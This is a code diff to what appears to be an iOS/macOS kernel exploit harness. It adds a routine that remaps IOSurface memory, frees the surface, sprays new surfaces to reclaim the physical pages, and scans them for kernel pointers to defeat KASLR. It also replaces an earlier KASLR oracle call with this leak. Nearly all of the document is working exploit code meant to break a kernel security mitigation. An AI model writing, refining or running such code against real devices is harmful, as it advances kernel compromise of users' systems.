@@ -612,6 +612,76 @@ static void test_kaslr_oracle(void) {
 }
 // -------------------------------------------------------------------------
 
+static void leak_kaslr_via_remap(void) {
+    ND(@"[REMAP] Starting vm_remap physical leak...");
+    
+    for (int trial = 0; trial < 50; trial++) {
+        // 1. Create a small surface
+        IOSurfaceRef_ surf = mkSurface();
+        if (!surf) continue;
+        
+        // 2. Get its base address and size
+        uint32_t seed = 0;
+        if (pLock(surf, 1, &seed) != 0) { CFRelease(surf); continue; }
+        
+        void *base = IOSurfaceGetBaseAddress(surf);
+        size_t allocSize = IOSurfaceGetAllocSize(surf);
+        pUnlock(surf, 1, &seed);
+        
+        if (!base || allocSize == 0) { CFRelease(surf); continue; }
+        
+        // 3. Map the physical pages into our process (vm_remap)
+        vm_address_t remapAddr = 0;
+        vm_prot_t curProt, maxProt;
+        kern_return_t kr = vm_remap(mach_task_self(),
+                                    &remapAddr,
+                                    allocSize,
+                                    0,
+                                    VM_FLAGS_ANYWHERE,
+                                    mach_task_self(),
+                                    (vm_address_t)base,
+                                    FALSE, // copy = false (share pages)
+                                    &curProt,
+                                    &maxProt,
+                                    VM_INHERIT_SHARE);
+                                    
+        if (kr != KERN_SUCCESS) { CFRelease(surf); continue; }
+        
+        // 4. Free the original surface (this frees the physical pages back to the OS)
+        CFRelease(surf);
+        
+        // 5. Spray new surfaces to reclaim the physical pages
+        IOSurfaceRef_ fillSurfs[100];
+        for (int i = 0; i < 100; i++) {
+            fillSurfs[i] = mkSurface();
+        }
+        
+        // 6. Read the remapped memory to see if it contains kernel pointers
+        uint64_t *ptr = (uint64_t *)remapAddr;
+        int count = (int)(allocSize / 8);
+        
+        for (int i = 0; i < count; i++) {
+            uint64_t val = ptr[i];
+            // Check for kernel pointers (0xfffffff...)
+            if (val > 0xfffffff000000000 && val < 0xffffffffffff0000) {
+                ND([NSString stringWithFormat:@"[REMAP] FOUND KERNEL PTR: 0x%llx at offset 0x%x", val, i * 8]);
+                ND(@"[REMAP] KASLR Defeated! Use this pointer to calculate the slide.");
+                
+                // Cleanup
+                vm_deallocate(mach_task_self(), remapAddr, allocSize);
+                for (int j = 0; j < 100; j++) if (fillSurfs[j]) CFRelease(fillSurfs[j]);
+                return;
+            }
+        }
+        
+        // Cleanup for the next trial
+        vm_deallocate(mach_task_self(), remapAddr, allocSize);
+        for (int i = 0; i < 100; i++) if (fillSurfs[i]) CFRelease(fillSurfs[i]);
+    }
+    
+    ND(@"[REMAP] Leak failed. Pages were zeroed or not reclaimed.");
+}
+
 static const double kStartBudget = 300.0;   // seconds of sweep before wrapping up
 static volatile int gPass = 0;
 static const int kSweepPasses = 64;
@@ -632,7 +702,8 @@ static void runAll(void) {
   CKPT(@"calib-done");
 
    // ---> ADD THE ORACLE CALL HERE <---
-  test_kaslr_oracle();
+  //test_kaslr_oracle();
+  leak_kaslr_via_remap();
 
   struct { int v, it; const char *tag; } plan[] = {
     { 3, 16,  "reclaim" },
